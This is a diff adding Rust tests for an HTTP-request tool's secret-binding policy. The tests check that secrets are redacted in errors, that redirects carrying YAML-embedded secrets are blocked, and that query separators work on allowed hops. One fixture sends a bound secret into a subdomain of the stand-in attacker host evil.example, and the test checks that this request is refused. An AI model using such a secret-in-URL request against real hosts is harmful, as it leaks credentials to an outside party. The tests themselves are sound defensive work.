@@ -25166,6 +25166,32 @@ fn refused_redirect_redacts_literal_credential_embedded_in_origin() {
 }
 
 #[test]
+fn percent_encoded_bound_secret_refusal_redacts_decoded_origin() {
+    let dir = TestDir::new("policy-percent-secret-origin");
+    dir.write("suzi.toml", "[secrets.hosts]\napi = [\"127.0.0.1\"]\n");
+    dir.write(
+        "decoded.http",
+        "GET https://x{{secret:api}}.evil.example/\n",
+    );
+    let secret = "secret%2Dvalue-71";
+    for dry in [true, false] {
+        let mut args = vec!["run", "decoded.http", "--json"];
+        if dry {
+            args.insert(2, "--dry-run");
+        }
+        let out = suzi_with_env(dir.path(), &args, &[("SUZI_SECRET_API", secret)]);
+        assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+        let doc = json(&out);
+        let error = doc["results"][0]["error"].as_str().unwrap_or("");
+        assert!(error.contains("refused GET"), "{error}");
+        assert!(error.contains("x***.evil.example"), "{error}");
+        let rendered = stdout(&out) + &stderr(&out);
+        assert!(!rendered.contains("secret-value-71"), "{rendered}");
+        assert!(!rendered.contains(secret), "{rendered}");
+    }
+}
+
+#[test]
 fn bound_secret_header_text_with_colon_follows_allowed_redirect() {
     let dir = TestDir::new("policy-header-colon-text");
     let source = TestServer::start();
@@ -25331,9 +25357,15 @@ fn bound_secret_multiline_bodies_follow_allowed_redirect() {
     let secret = "password";
     dir.write("suzi.toml", "[secrets.hosts]\napi = [\"127.0.0.1\"]\n");
     let yaml_body = "password: {{secret:api}}\nnote: hello";
+    let yaml_comment = "password: {{secret:api}}\n# comment";
+    let yaml_plain = "password: {{secret:api}}\nplain";
+    let yaml_list = "password: {{secret:api}}\n- item";
     let form_body = "password={{secret:api}}\nnote=hello";
     for (file, content_type, body) in [
         ("yaml.http", "application/yaml", yaml_body),
+        ("yaml-comment.http", "application/yaml", yaml_comment),
+        ("yaml-plain.http", "application/yaml", yaml_plain),
+        ("yaml-list.http", "application/yaml", yaml_list),
         ("form.http", "application/x-www-form-urlencoded", form_body),
     ] {
         dir.write(
@@ -25357,7 +25389,7 @@ fn bound_secret_multiline_bodies_follow_allowed_redirect() {
             stderr(&out)
         );
     }
-    assert_eq!(target.request_count(), 2);
+    assert_eq!(target.request_count(), 5);
 }
 
 #[test]
@@ -25521,6 +25553,46 @@ fn bound_secret_oauth_token_redirect_with_client_identity_is_blocked() {
     );
     assert_eq!(target.request_count(), 0);
     assert!(!stdout(&out).contains(secret));
+}
+
+#[test]
+fn bound_secret_yaml_space_and_single_quoted_keys_block_redirect() {
+    let source = TestServer::start();
+    let target = TestServer::start();
+    for (label, body, literal) in [
+        (
+            "yaml-space-key",
+            "{{secret:api}} x: literal-yaml-space-key-password-999\n",
+            "literal-yaml-space-key-password-999",
+        ),
+        (
+            "yaml-single-quote-key",
+            "'{{secret:api}}''x': literal-yaml-quote-key-password-999\n",
+            "literal-yaml-quote-key-password-999",
+        ),
+    ] {
+        let dir = TestDir::new(label);
+        dir.write("suzi.toml", "[secrets.hosts]\napi = [\"127.0.0.1\"]\n");
+        dir.write(
+            "key.http",
+            &format!(
+                "POST {}/redirect-to-port-307?port={}\nContent-Type: application/yaml\n\n{body}",
+                source.base(),
+                target.addr.port()
+            ),
+        );
+        let out = suzi_with_env(
+            dir.path(),
+            &["run", "key.http", "--json"],
+            &[("SUZI_SECRET_API", "password")],
+        );
+        assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+        let doc = json(&out);
+        let error = doc["results"][0]["error"].as_str().unwrap_or("");
+        assert!(error.contains("blocked redirect"), "{error}");
+        assert!(!stdout(&out).contains(literal));
+        assert_eq!(target.request_count(), 0);
+    }
 }
 
 #[test]
@@ -25840,6 +25912,30 @@ fn bound_secret_url_query_follows_allowed_hop_and_blocks_literal_query() {
     assert_eq!(out.status.code(), Some(0), "stderr: {}", stderr(&out));
     assert_eq!(target.request_count(), 1);
     assert!(!stdout(&out).contains(secret));
+
+    for (file, separator) in [("allowed-semicolon.http", ';'), ("allowed-comma.http", ',')] {
+        dir.write(
+            file,
+            &format!(
+                "# @assert status == 200\nPOST {}/redirect-to-port-307?token={{{{secret:api}}}}{separator}x=1&port={}\n",
+                source.base(),
+                target.addr.port()
+            ),
+        );
+        let out = suzi_with_env(
+            dir.path(),
+            &["run", file, "--json"],
+            &[("SUZI_SECRET_API", secret)],
+        );
+        assert_eq!(
+            out.status.code(),
+            Some(0),
+            "stdout: {} stderr: {}",
+            stdout(&out),
+            stderr(&out)
+        );
+    }
+    assert_eq!(target.request_count(), 3);
 
     let before = target.request_count();
     dir.write(
